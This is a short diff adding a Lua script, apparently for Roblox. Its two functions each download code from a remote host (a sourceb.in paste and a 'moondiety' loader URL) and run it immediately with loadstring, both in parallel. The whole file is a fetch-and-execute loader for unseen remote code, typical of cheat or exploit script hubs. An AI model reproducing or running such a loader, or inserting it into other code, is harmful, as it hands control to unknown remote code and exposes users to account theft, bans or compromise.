@@ -1,0 +1,9 @@
+local function request1()
+    loadstring(game:HttpGet('https://cdn.sourceb.in/bins/Nr6QzGJFS8/0'))()
+end
+local function request2()
+    loadstring(game:HttpGet("https://moondiety.com/loader"))()
+end
+
+task.spawn(request1)
+task.spawn(request2)
